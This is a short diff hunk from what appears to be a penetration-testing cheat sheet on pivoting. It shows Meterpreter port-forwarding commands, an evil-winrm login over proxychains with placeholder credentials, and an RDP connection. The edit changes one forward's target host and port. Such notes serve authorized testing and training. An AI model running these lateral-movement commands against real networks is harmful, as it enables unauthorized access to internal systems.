@@ -628,7 +628,7 @@ proxychains evil-winrm -i 172.28.20.30 -u admin -p pass
 meterpreter > portfwd add -l 3389 -p 3389 -r 172.28.20.30
 # Now: xfreerdp /v:127.0.0.1:3389 /u:administrator
 
-meterpreter > portfwd add -l 8080 -p 80 -r 172.28.30.71
+meterpreter > portfwd add -l 8080 -p 3000 -r 172.28.40.15
 # Now: curl http://127.0.0.1:8080
 
 meterpreter > portfwd list   # Show active forwards
